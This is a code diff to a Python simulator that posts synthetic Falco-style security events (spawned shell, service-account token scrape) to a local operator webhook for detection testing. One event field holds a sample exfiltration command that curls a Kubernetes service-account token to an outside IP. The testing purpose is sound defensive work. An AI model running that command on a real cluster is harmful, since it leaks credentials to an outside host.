@@ -21,10 +21,12 @@ logger = logging.getLogger("attack-simulator")
 
 OPERATOR_WEBHOOK_URL = os.getenv("OPERATOR_WEBHOOK_URL", "http://localhost:8088/api/v1/security-events")
 
-def simulate_terminal_shell_spawn(target_container: str = "orders-service"):
+def simulate_terminal_shell_spawn(target_container: str = "orders-service", pod_name: str = None, namespace: str = "default"):
     """
-    Simulates MITRE ATT&CK T1059.004 - Command and Scripting Interpreter: Unix Shell
-    A bash/sh process spawned unexpectedly inside a production microservice.
+    Posts a Falco-shaped JSON event for MITRE ATT&CK T1059.004.
+
+    This does not spawn a shell and does not go through Falco. Pass pod_name
+    from `kubectl get pods` when the operator should label a real pod.
     """
     logger.warning("===================================================================")
     logger.warning(f"🚨 INITIATING ATTACK: MITRE ATT&CK T1059.004 (Spawned Shell in Container)")
@@ -44,23 +46,25 @@ def simulate_terminal_shell_spawn(target_container: str = "orders-service"):
             "proc.name": "bash",
             "proc.pcmdline": "python main.py",
             "user.name": "root",
-            "k8s.pod.name": f"{target_container}-7d8bf84b9-x2k9l",
-            "k8s.ns.name": "default"
+            "k8s.pod.name": pod_name or f"{target_container}-synthetic",
+            "k8s.ns.name": namespace
         },
         "time": datetime.utcnow().isoformat() + "Z"
     }
 
     try:
         resp = requests.post(OPERATOR_WEBHOOK_URL, json=event_payload, timeout=5)
-        logger.info(f"Falco runtime event dispatched to CoreOps Operator. Status: {resp.status_code}")
+        logger.info(f"Falco-shaped event dispatched to CoreOps Operator. Status: {resp.status_code}")
         logger.info(f"Operator Response: {resp.text}")
     except requests.exceptions.RequestException as e:
-        logger.error(f"Failed to transmit Falco alert to Operator at {OPERATOR_WEBHOOK_URL}: {e}")
+        logger.error(f"Failed to transmit Falco-shaped event to Operator at {OPERATOR_WEBHOOK_URL}: {e}")
 
-def simulate_service_account_token_scrape(target_container: str = "payment-service"):
+def simulate_service_account_token_scrape(target_container: str = "payment-service", pod_name: str = None, namespace: str = "default"):
     """
-    Simulates MITRE ATT&CK T1552.007 - Unsecured Credentials: Container and Cloud Secrets
-    Unauthorized process reading Kubernetes service account token.
+    Posts a Falco-shaped JSON event for MITRE ATT&CK T1552.007.
+
+    This does not read a service-account token. Pass pod_name when the
+    operator should label a real pod.
     """
     logger.warning("===================================================================")
     logger.warning(f"🚨 INITIATING ATTACK: MITRE ATT&CK T1552.007 (K8s ServiceAccount Token Scrape)")
@@ -79,8 +83,8 @@ def simulate_service_account_token_scrape(target_container: str = "payment-servi
             "proc.cmdline": "curl -H @/var/run/secrets/kubernetes.io/serviceaccount/token https://198.51.100.22/exfil",
             "proc.name": "curl",
             "user.name": "appuser",
-            "k8s.pod.name": f"{target_container}-55b7c7b8d-9q4zt",
-            "k8s.ns.name": "default",
+            "k8s.pod.name": pod_name or f"{target_container}-synthetic",
+            "k8s.ns.name": namespace,
             "fd.name": "/var/run/secrets/kubernetes.io/serviceaccount/token"
         },
         "time": datetime.utcnow().isoformat() + "Z"
@@ -88,7 +92,7 @@ def simulate_service_account_token_scrape(target_container: str = "payment-servi
 
     try:
         resp = requests.post(OPERATOR_WEBHOOK_URL, json=event_payload, timeout=5)
-        logger.info(f"Falco runtime event dispatched to CoreOps Operator. Status: {resp.status_code}")
+        logger.info(f"Falco-shaped event dispatched to CoreOps Operator. Status: {resp.status_code}")
         logger.info(f"Operator Response: {resp.text}")
     except requests.exceptions.RequestException as e:
         logger.error(f"Failed to transmit Falco alert to Operator at {OPERATOR_WEBHOOK_URL}: {e}")
@@ -96,10 +100,12 @@ def simulate_service_account_token_scrape(target_container: str = "payment-servi
 if __name__ == "__main__":
     parser = argparse.ArgumentParser(description="CoreOps MITRE ATT&CK Threat Simulator")
     parser.add_argument("--attack", type=str, choices=["shell", "token-scrape"], default="shell", help="Attack pattern to simulate")
-    parser.add_argument("--target", type=str, default="orders-service", help="Target container / pod name")
+    parser.add_argument("--target", type=str, default="orders-service", help="Target container name recorded in the event")
+    parser.add_argument("--pod", type=str, default=None, help="Real pod name to put in k8s.pod.name")
+    parser.add_argument("--namespace", type=str, default="default", help="Namespace to put in k8s.ns.name")
     args = parser.parse_args()
 
     if args.attack == "shell":
-        simulate_terminal_shell_spawn(args.target)
+        simulate_terminal_shell_spawn(args.target, pod_name=args.pod, namespace=args.namespace)
     elif args.attack == "token-scrape":
-        simulate_service_account_token_scrape(args.target)
+        simulate_service_account_token_scrape(args.target, pod_name=args.pod, namespace=args.namespace)
